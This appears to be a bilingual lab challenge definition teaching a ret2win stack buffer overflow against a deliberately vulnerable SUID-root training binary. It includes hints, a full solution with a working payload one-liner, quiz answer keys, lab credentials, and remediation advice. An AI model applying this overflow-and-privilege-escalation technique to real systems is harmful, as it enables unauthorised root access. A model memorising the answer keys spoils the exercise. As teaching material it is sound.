@@ -1,0 +1,272 @@
+id: bin01-overflow
+path: binary
+area: binary
+level: medio
+score: 6
+order: 1
+tags: [binary-exploitation, buffer-overflow, ret2win, pwn]
+guides: [linux-base, metodo, report]
+cwes: [121, 787]
+title: {it: "BIN01 · Stack overflow: dirottare l'esecuzione su win()", en: "BIN01 · Stack overflow: redirect execution to win()"}
+summary:
+  it: "Un piccolo programma C legge l'input in un buffer di stack senza controllarne la lunghezza. Lo riempi oltre il limite, sovrascrivi l'indirizzo di ritorno e dirotti l'esecuzione su una funzione win() che, SUID root, stampa la flag. Poi impari a compilarlo in sicurezza."
+  en: "A tiny C program reads input into a stack buffer without checking its length. You overfill it, overwrite the saved return address and redirect execution to a win() function that, being SUID root, prints the flag. Then you learn how to compile it safely."
+lesson:
+  it: |
+    ## Lo stack e l'indirizzo di ritorno
+    Quando un programma chiama una funzione, la CPU salva sullo **stack** l'**indirizzo di ritorno**: il
+    punto a cui tornare quando la funzione finisce. Nello stesso frame vivono anche le **variabili locali**,
+    come i buffer. Su x86-64 il layout di un frame tipico e', dal basso verso l'alto:
+
+    ```
+    [ buffer locale ][ RBP salvato (8 byte) ][ indirizzo di ritorno (8 byte) ]
+    ```
+
+    L'istruzione `ret` a fine funzione legge quell'indirizzo e ci salta. **Se riesci a sovrascriverlo, decidi
+    tu dove va l'esecuzione.**
+
+    ## Il difetto: input senza limiti in un buffer fisso
+    Se il programma copia l'input in un buffer di dimensione **fissa** senza controllare **quanti** byte
+    arrivano (`gets`, `scanf("%s")`, oppure `read(0, buf, 512)` in un `buf[64]`), i byte in eccesso **non si
+    fermano** alla fine del buffer: proseguono e sovrascrivono il RBP salvato e poi l'indirizzo di ritorno.
+    E' lo **stack buffer overflow** (CWE-121 *Stack-based Buffer Overflow*, CWE-787 *Out-of-bounds Write*).
+
+    ## ret2win: riusare codice gia' presente
+    La tecnica piu' semplice si chiama **ret2win**: nel binario esiste gia' una funzione (qui `win()`) che
+    non viene mai chiamata normalmente. Basta sovrascrivere l'indirizzo di ritorno con l'**indirizzo di
+    win()**: non serve iniettare codice (quindi NX non e' un problema), si riusa quello che c'e'.
+
+    Perche' sia **deterministico** per chi inizia, il binario e' compilato senza due protezioni:
+    - **niente stack canary** (`-fno-stack-protector`): un canary e' un valore segreto messo prima
+      dell'indirizzo di ritorno; se l'overflow lo altera, il programma aborta. Senza, l'overflow passa.
+    - **niente PIE** (`-no-pie`): con il PIE il codice viene caricato a un indirizzo casuale (con l'ASLR del
+      kernel) e `win()` cambia posto a ogni esecuzione; senza PIE l'indirizzo e' **fisso** e si legge una
+      volta per tutte con `nm`/`objdump`.
+
+    ## Due tappe
+    1. **Trovare l'offset**: quanti byte servono per arrivare esattamente all'indirizzo di ritorno
+       (dimensione del buffer + gli 8 byte del RBP salvato).
+    2. **Trovare l'indirizzo di win()** e metterlo lì, impacchettato in little-endian (8 byte).
+
+    La guida *Metodo* spiega come procedere con ordine; qui l'obiettivo è capire **perche'** l'input non
+    limitato e le protezioni mancanti sono pericolosi, e come si **compila in sicurezza**.
+  en: |
+    ## The stack and the return address
+    When a program calls a function, the CPU saves the **return address** on the **stack**: the point to go
+    back to when the function ends. The same frame also holds the **local variables**, such as buffers. On
+    x86-64 a typical frame looks like this, from low to high addresses:
+
+    ```
+    [ local buffer ][ saved RBP (8 bytes) ][ return address (8 bytes) ]
+    ```
+
+    The `ret` instruction at the end of a function reads that address and jumps to it. **If you can overwrite
+    it, you decide where execution goes.**
+
+    ## The flaw: unbounded input into a fixed buffer
+    If the program copies input into a **fixed-size** buffer without checking **how many** bytes arrive
+    (`gets`, `scanf("%s")`, or `read(0, buf, 512)` into a `buf[64]`), the extra bytes **do not stop** at the
+    end of the buffer: they keep going and overwrite the saved RBP and then the return address. This is the
+    **stack buffer overflow** (CWE-121 *Stack-based Buffer Overflow*, CWE-787 *Out-of-bounds Write*).
+
+    ## ret2win: reuse code that is already there
+    The simplest technique is called **ret2win**: the binary already contains a function (here `win()`) that
+    is never called on a normal path. You just overwrite the return address with the **address of win()**:
+    no code injection is needed (so NX is not a problem), you reuse what is already present.
+
+    To be **deterministic** for beginners, the binary is compiled without two protections:
+    - **no stack canary** (`-fno-stack-protector`): a canary is a secret value placed right before the
+      return address; if the overflow changes it, the program aborts. Without it, the overflow goes through.
+    - **no PIE** (`-no-pie`): with PIE the code is loaded at a random address (via the kernel's ASLR) and
+      `win()` moves every run; without PIE the address is **fixed** and you read it once with `nm`/`objdump`.
+
+    ## Two steps
+    1. **Find the offset**: how many bytes are needed to reach exactly the return address (buffer size plus
+       the 8 bytes of the saved RBP).
+    2. **Find win()'s address** and put it there, packed little-endian (8 bytes).
+
+    The *Method* guide shows how to work in order; here the goal is to understand **why** unbounded input and
+    missing protections are dangerous, and how to **compile safely**.
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul nodo laboratorio della *Ditta Morandi*, **10.66.80.10**,
+    con le credenziali **utente / utente**.
+
+    Sul sistema c'e' un programma didattico SUID root: **`/usr/local/bin/vuln`** (sorgenti in
+    `/usr/local/src/vuln.c`). Legge dell'input e contiene una funzione `win()` che non viene mai
+    richiamata sul percorso normale.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. provoca un **overflow dello stack** nel buffer di `vuln`, sovrascrivi l'indirizzo di ritorno e
+       **dirotta l'esecuzione su `win()`**: girando come root, stampera' la flag finale;
+    3. leggi la flag di root e annota **la classe di vulnerabilita'**, **la funzione non sicura** usata e
+       **quale protezione** avrebbe fermato questo ret2win.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s lab node, **10.66.80.10**, with the credentials
+    **utente / utente**.
+
+    On the system there is a SUID-root training program: **`/usr/local/bin/vuln`** (source in
+    `/usr/local/src/vuln.c`). It reads input and contains a `win()` function that is never called on a
+    normal path.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. trigger a **stack overflow** in `vuln`'s buffer, overwrite the saved return address and **redirect
+       execution to `win()`**: running as root, it will print the final flag;
+    3. read the root flag and note **the vulnerability class**, **the unsafe function** used and **which
+       protection** would have stopped this ret2win.
+networks:
+  - {name: lan, subnet: 10.66.80.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.80.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root via ret2win", en: "Root via ret2win"}, points: 40, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: classe, points: 5, prompt: {it: "Qual e' la classe di vulnerabilita' sfruttata?", en: "What is the class of vulnerability exploited?"}, answers: ["stack buffer overflow", "buffer overflow", "stack overflow", "overflow", "re:(?i)buffer.?overflow|stack.?overflow|overflow"]}
+  - {id: funzione, points: 5, prompt: {it: "Quale funzione non sicura (lettura senza limiti) causa l'overflow?", en: "Which unsafe function (unbounded read) causes the overflow?"}, answers: ["read", "gets", "scanf", "re:(?i)gets|scanf|read"]}
+  - {id: protezione, points: 5, prompt: {it: "Quale protezione, se attiva, fermerebbe questo ret2win a indirizzo fisso?", en: "Which protection, if enabled, would stop this fixed-address ret2win?"}, answers: ["PIE", "ASLR", "stack canary", "canary", "stack protector", "re:(?i)pie|aslr|canary|stack.?protector"]}
+hints:
+  - {cost: 2, text: {it: "L'input non ha limiti di lunghezza: `read(0, buf, 512)` scrive fino a 512 byte in un `buf[64]`. Dai in pasto piu' di 64 byte e vedrai lo stack overflow (il programma va in crash con 'Segmentation fault' perche' sovrascrivi l'indirizzo di ritorno con spazzatura).", en: "The input has no length limit: `read(0, buf, 512)` writes up to 512 bytes into a `buf[64]`. Feed more than 64 bytes and you will see the stack overflow (the program crashes with 'Segmentation fault' because you overwrote the return address with garbage)."}}
+  - {cost: 4, text: {it: "Non devi iniettare codice: esiste gia' `win()`. Prendi il suo indirizzo (il binario e' -no-pie, indirizzo fisso): `nm /usr/local/bin/vuln | grep -w win` oppure `objdump -d /usr/local/bin/vuln | grep -A1 '<win>:'`.", en: "You don't need to inject code: `win()` already exists. Get its address (the binary is -no-pie, fixed address): `nm /usr/local/bin/vuln | grep -w win` or `objdump -d /usr/local/bin/vuln | grep -A1 '<win>:'`."}}
+  - {cost: 6, text: {it: "L'indirizzo di ritorno va sovrascritto dopo l'offset = dimensione del buffer + 8 byte del RBP salvato. Dai sorgenti `buf[64]` -> offset 72. Payload: `python3 -c \"import sys,struct; sys.stdout.buffer.write(b'A'*72+struct.pack('<Q',WIN_ADDR))\" | /usr/local/bin/vuln`. Conferma l'offset con `objdump -d` (cerca `sub $0x40,%rsp` in `vuln`).", en: "The return address must be overwritten after offset = buffer size + the 8 bytes of the saved RBP. From the source `buf[64]` -> offset 72. Payload: `python3 -c \"import sys,struct; sys.stdout.buffer.write(b'A'*72+struct.pack('<Q',WIN_ADDR))\" | /usr/local/bin/vuln`. Confirm the offset with `objdump -d` (look for `sub $0x40,%rsp` in `vuln`)."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.80.10          # password: utente
+    cat ~/user.txt                  # flag utente (leggibile direttamente)
+    cat ~/LEGGIMI.txt               # accenna a /usr/local/bin/vuln e ai sorgenti
+    id                              # utente normale: niente sudo, niente gruppi speciali
+    ```
+
+    ## 2. Ricognizione del binario (osservazioni stile checksec)
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> bit SUID (la 's'), proprietario root: girera' come root
+    file /usr/local/bin/vuln
+    # ELF 64-bit ... no PIE (è un "executable", non "PIE/shared object") -> indirizzi FISSI
+    ```
+    Protezioni rilevanti per noi: **No canary** (l'overflow non viene rilevato) e **No PIE** (gli indirizzi
+    non cambiano). NX puo' essere attivo: non ci serve eseguire shellcode.
+
+    Leggi i sorgenti (`cat /usr/local/src/vuln.c`): il buffer e' `char buf[64]` e la lettura e'
+    `read(0, buf, 512)` — **512 byte in 64**: overflow garantito. C'e' una `win()` mai chiamata che apre e
+    stampa `/root/root.txt`.
+
+    ## 3. Trovare l'offset (buffer + RBP salvato)
+    L'indirizzo di ritorno sta subito dopo il buffer e il RBP salvato:
+    ```
+    objdump -d /usr/local/bin/vuln | sed -n '/<vuln>:/,/ret/p'
+    #   push   %rbp
+    #   mov    %rsp,%rbp
+    #   sub    $0x40,%rsp          <- 0x40 = 64 byte per il buffer
+    #   ...
+    #   lea    -0x40(%rbp),%rax    <- buf sta a rbp-64
+    ```
+    Quindi: 64 (buffer) + 8 (RBP salvato) = **72 byte** prima dell'indirizzo di ritorno.
+
+    ## 4. Trovare l'indirizzo di win()
+    Il binario e' `-no-pie`, l'indirizzo e' fisso:
+    ```
+    nm /usr/local/bin/vuln | grep -w win
+    # 0000000000401186 T win        (esempio: usa SEMPRE il valore del TUO binario)
+    ```
+
+    ## 5. Costruire il payload e prendere root
+    72 byte di riempimento + l'indirizzo di win() impacchettato little-endian (8 byte):
+    ```
+    WIN=$(nm /usr/local/bin/vuln | awk '$3=="win"{print $1}')
+    python3 -c "import sys,struct; sys.stdout.buffer.write(b'A'*72+struct.pack('<Q',int('$WIN',16)))" \
+      | /usr/local/bin/vuln
+    # == programma didattico: stack overflow (ret2win) ==
+    # ...
+    # <-- la flag di /root/root.txt stampata da win(), che gira come root
+    ```
+    `vuln` ritorna da `vuln()` sull'indirizzo che hai messo (win); `win()`, con euid=root grazie al bit
+    SUID, apre `/root/root.txt` con `open/read/write` (niente shell, niente problema dash) e la stampa.
+
+    ## Perche' succede e come si corregge (il punto della lezione)
+    - **Input senza limiti** (CWE-121/787): `read(0, buf, 512)` (come `gets`/`scanf("%s")`) non conosce la
+      dimensione del buffer. Rimedio: usare **input limitato** — `fgets(buf, sizeof(buf), stdin)`, o
+      `read(0, buf, sizeof(buf))`, o `scanf("%63s")` — la dimensione del buffer e' sempre il tetto.
+    - **Niente stack canary**: senza, l'overflow dell'indirizzo di ritorno passa inosservato. Rimedio:
+      compilare con `-fstack-protector-strong` (il default su Debian): un canary alterato fa abortire.
+    - **Niente PIE, indirizzi fissi**: rendono banale puntare a `win()`. Rimedio: `-fPIE -pie` + **ASLR**
+      del kernel (`/proc/sys/kernel/randomize_va_space = 2`) -> gli indirizzi cambiano a ogni esecuzione.
+    - **Difesa in profondita'**: aggiungi `-D_FORTIFY_SOURCE=2 -O2` (controlli su funzioni rischiose) e
+      lascia **NX** attivo. In sintesi, compila come:
+      `gcc -O2 -fstack-protector-strong -fPIE -pie -D_FORTIFY_SOURCE=2 -o vuln vuln.c`.
+    - **Mai il bit SUID** su strumenti simili: `chmod u-s /usr/local/bin/vuln`. Un programma che tocca file
+      di root deve girare come servizio dedicato a privilegi minimi, non SUID root.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.80.10          # password: utente
+    cat ~/user.txt                  # user flag (directly readable)
+    cat ~/LEGGIMI.txt               # mentions /usr/local/bin/vuln and the source
+    id                              # a normal user: no sudo, no special groups
+    ```
+
+    ## 2. Binary recon (checksec-style observations)
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> SUID bit (the 's'), owner root: it runs as root
+    file /usr/local/bin/vuln
+    # ELF 64-bit ... no PIE (an "executable", not "PIE/shared object") -> FIXED addresses
+    ```
+    Protections that matter here: **No canary** (the overflow is not detected) and **No PIE** (addresses do
+    not change). NX may be on: we do not need to run shellcode.
+
+    Read the source (`cat /usr/local/src/vuln.c`): the buffer is `char buf[64]` and the read is
+    `read(0, buf, 512)` — **512 bytes into 64**: guaranteed overflow. There is a `win()`, never called, that
+    opens and prints `/root/root.txt`.
+
+    ## 3. Find the offset (buffer + saved RBP)
+    The return address sits right after the buffer and the saved RBP:
+    ```
+    objdump -d /usr/local/bin/vuln | sed -n '/<vuln>:/,/ret/p'
+    #   push   %rbp
+    #   mov    %rsp,%rbp
+    #   sub    $0x40,%rsp          <- 0x40 = 64 bytes for the buffer
+    #   ...
+    #   lea    -0x40(%rbp),%rax    <- buf is at rbp-64
+    ```
+    So: 64 (buffer) + 8 (saved RBP) = **72 bytes** before the return address.
+
+    ## 4. Find win()'s address
+    The binary is `-no-pie`, the address is fixed:
+    ```
+    nm /usr/local/bin/vuln | grep -w win
+    # 0000000000401186 T win        (example: ALWAYS use the value from YOUR binary)
+    ```
+
+    ## 5. Build the payload and take root
+    72 filler bytes + win()'s address packed little-endian (8 bytes):
+    ```
+    WIN=$(nm /usr/local/bin/vuln | awk '$3=="win"{print $1}')
+    python3 -c "import sys,struct; sys.stdout.buffer.write(b'A'*72+struct.pack('<Q',int('$WIN',16)))" \
+      | /usr/local/bin/vuln
+    # == programma didattico: stack overflow (ret2win) ==
+    # ...
+    # <-- the /root/root.txt flag, printed by win() running as root
+    ```
+    `vuln` returns from `vuln()` into the address you placed (win); `win()`, with euid=root thanks to the
+    SUID bit, opens `/root/root.txt` with `open/read/write` (no shell, no dash problem) and prints it.
+
+    ## Why it happens and how to fix it (the point of the lesson)
+    - **Unbounded input** (CWE-121/787): `read(0, buf, 512)` (like `gets`/`scanf("%s")`) does not know the
+      buffer size. Fix: use **bounded input** — `fgets(buf, sizeof(buf), stdin)`, or
+      `read(0, buf, sizeof(buf))`, or `scanf("%63s")` — the buffer size is always the ceiling.
+    - **No stack canary**: without it, overwriting the return address goes unnoticed. Fix: compile with
+      `-fstack-protector-strong` (the default on Debian): a changed canary aborts the program.
+    - **No PIE, fixed addresses**: they make pointing at `win()` trivial. Fix: `-fPIE -pie` + kernel
+      **ASLR** (`/proc/sys/kernel/randomize_va_space = 2`) -> addresses change every run.
+    - **Defense in depth**: add `-D_FORTIFY_SOURCE=2 -O2` (checks on risky functions) and keep **NX** on.
+      In short, compile as:
+      `gcc -O2 -fstack-protector-strong -fPIE -pie -D_FORTIFY_SOURCE=2 -o vuln vuln.c`.
+    - **Never the SUID bit** on tools like this: `chmod u-s /usr/local/bin/vuln`. A program that touches
+      root's files should run as a dedicated least-privilege service, not SUID root.
